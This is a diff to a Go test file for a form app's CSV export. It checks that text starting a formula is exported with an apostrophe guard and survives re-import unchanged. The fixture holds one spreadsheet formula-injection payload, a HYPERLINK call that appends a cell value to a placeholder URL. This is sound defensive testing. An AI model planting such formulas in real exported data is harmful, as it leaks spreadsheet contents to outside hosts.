@@ -431,6 +431,77 @@ func TestFormExport_CSV(t *testing.T) {
 	}
 }
 
+// A record's text that would start a formula is exported with an apostrophe
+// in front, so it does not run when an administrator opens the file in a
+// spreadsheet; numbers stay as they are, and the exported file imported again
+// gives the text back unchanged (2026-12-26).
+func TestFormExport_FormulaTextIsGuardedAndRoundTrips(t *testing.T) {
+	f := setupTransferFixture(t)
+	const formula = `=HYPERLINK("https://example.com/?"&A2,"open")`
+	in := "Employee Name,Hours\n\"" + strings.ReplaceAll(formula, `"`, `""`) + "\",3\n"
+	if status, body := f.jsonRequest(t, "POST", fmt.Sprintf("/api/forms/%s/import", f.formID), f.exporterSub, map[string]any{"csv": in}); status != http.StatusOK {
+		t.Fatalf("import status = %d, body = %v", status, body)
+	}
+
+	resp := f.request(t, "GET", fmt.Sprintf("/api/forms/%s/export", f.formID), f.exporterSub, nil)
+	defer resp.Body.Close() //nolint:errcheck
+	raw, err := io.ReadAll(resp.Body)
+	if err != nil {
+		t.Fatal(err)
+	}
+	rows, err := csv.NewReader(bytes.NewReader(raw)).ReadAll()
+	if err != nil {
+		t.Fatalf("parse csv: %v", err)
+	}
+	name, hours := -1, -1
+	for i, h := range rows[0] {
+		switch h {
+		case "employee_name":
+			name = i
+		case "hours":
+			hours = i
+		}
+	}
+	guarded := 0
+	for _, r := range rows[1:] {
+		if r[name] == formula {
+			t.Errorf("the export wrote the formula as it is: %q", r[name])
+		}
+		if r[name] == "'"+formula {
+			guarded++
+			if r[hours] != "3" {
+				t.Errorf("hours = %q, want 3", r[hours])
+			}
+		}
+	}
+	if guarded != 1 {
+		t.Fatalf("guarded rows = %d, want 1: %v", guarded, rows)
+	}
+
+	if status, body := f.jsonRequest(t, "POST", fmt.Sprintf("/api/forms/%s/import", f.formID), f.exporterSub, map[string]any{"csv": string(raw)}); status != http.StatusOK {
+		t.Fatalf("re-import status = %d, body = %v", status, body)
+	}
+	resp2 := f.request(t, "GET", fmt.Sprintf("/api/forms/%s/records", f.formID), f.exporterSub, nil)
+	defer resp2.Body.Close() //nolint:errcheck
+	var records []map[string]any
+	if err := json.NewDecoder(resp2.Body).Decode(&records); err != nil {
+		t.Fatal(err)
+	}
+	same := 0
+	for _, r := range records {
+		data, _ := r["data"].(map[string]any)
+		switch data["employee_name"] {
+		case formula:
+			same++
+		case "'" + formula:
+			t.Errorf("the re-import kept the apostrophe")
+		}
+	}
+	if same != 2 {
+		t.Errorf("records holding the formula text = %d, want 2 (imported, then exported and imported again)", same)
+	}
+}
+
 // TestFormRecords_FiltersHiddenDimensionMember is a regression test for a
 // real gap: crudapp.Store.ListRecords took no access parameter at all, so
 // GET /api/forms/{id}/records and .../export returned every record
